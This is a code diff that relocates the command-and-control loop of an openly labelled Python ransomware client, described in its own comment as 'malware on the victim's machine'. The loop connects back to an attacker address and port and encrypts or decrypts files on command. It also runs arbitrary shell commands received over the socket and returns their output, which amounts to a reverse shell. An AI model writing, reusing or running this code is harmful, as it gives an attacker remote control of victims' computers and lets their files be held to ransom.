@@ -5,55 +5,6 @@ import os
 import time
 import base64
 import tkinter as tk
-
-# Client acts as the malware on the victim's machine
-ATTACKER_IP = "192.168.1.115"
-ATTACKER_PORT = 5000
-is_connected = False
-with socket.socket() as soc:
-    while not is_connected:
-        try:
-        # Connect to the attacker and wait for a command
-            soc.connect((ATTACKER_IP, ATTACKER_PORT)) 
-        except Exception as e:
-            time.sleep(3600)
-            continue
-
-        is_connected = True
-        rans = Ransomware()
-        result = "no output"
-        while True:
-            command = soc.recv(256).decode()
-            if command.lower() == "q":
-                break 
-            if command[:7] == "encrypt":
-                if command[8:10] == "-f":
-                    result = rans.execute_encryption(command[11:],force = True)
-                else:
-                    result = rans.execute_encryption(command[8:])
-                
-            elif command[:7] == "decrypt":
-                if command[8:10] == "-f":
-                    result = rans.execute_decryption(command[11:], force = True)
-                else:
-                    result = rans.execute_decryption(command[8:])
-            else:
-                if command[:2] == "cd" and len(command) > 2:
-                    try:
-                        os.chdir(command[3:])
-                        result = os.getcwd()
-                    except FileNotFoundError as e:
-                        result = str(e)
-                    soc.send(result.encode())
-                    continue
-                # Execute the command and send back the output
-                process = subprocess.run(
-                    command, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE
-                )
-                result = process.stdout + process.stderr
-            if isinstance(result, str):                
-                result = result.encode()
-            soc.send(result or "No output".encode())
     
 
 class Ransomware:
@@ -148,4 +99,52 @@ class Ransomware:
             return "Files decrypted successfuly"
         else:
             return "Files are not encrytpted"
-        
+
+# Client acts as the malware on the victim's machine
+ATTACKER_IP = "192.168.1.115"
+ATTACKER_PORT = 5000
+is_connected = False
+with socket.socket() as soc:
+    while not is_connected:
+        try:
+        # Connect to the attacker and wait for a command
+            soc.connect((ATTACKER_IP, ATTACKER_PORT)) 
+        except Exception as e:
+            time.sleep(3600)
+            continue
+
+        is_connected = True
+        rans = Ransomware()
+        result = "no output"
+        while True:
+            command = soc.recv(256).decode()
+            if command.lower() == "q":
+                break 
+            if command[:7] == "encrypt":
+                if command[8:10] == "-f":
+                    result = rans.execute_encryption(command[11:],force = True)
+                else:
+                    result = rans.execute_encryption(command[8:])
+                
+            elif command[:7] == "decrypt":
+                if command[8:10] == "-f":
+                    result = rans.execute_decryption(command[11:], force = True)
+                else:
+                    result = rans.execute_decryption(command[8:])
+            else:
+                if command[:2] == "cd" and len(command) > 2:
+                    try:
+                        os.chdir(command[3:])
+                        result = os.getcwd()
+                    except FileNotFoundError as e:
+                        result = str(e)
+                    soc.send(result.encode())
+                    continue
+                # Execute the command and send back the output
+                process = subprocess.run(
+                    command, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE
+                )
+                result = process.stdout + process.stderr
+            if isinstance(result, str):                
+                result = result.encode()
+            soc.send(result or "No output".encode())
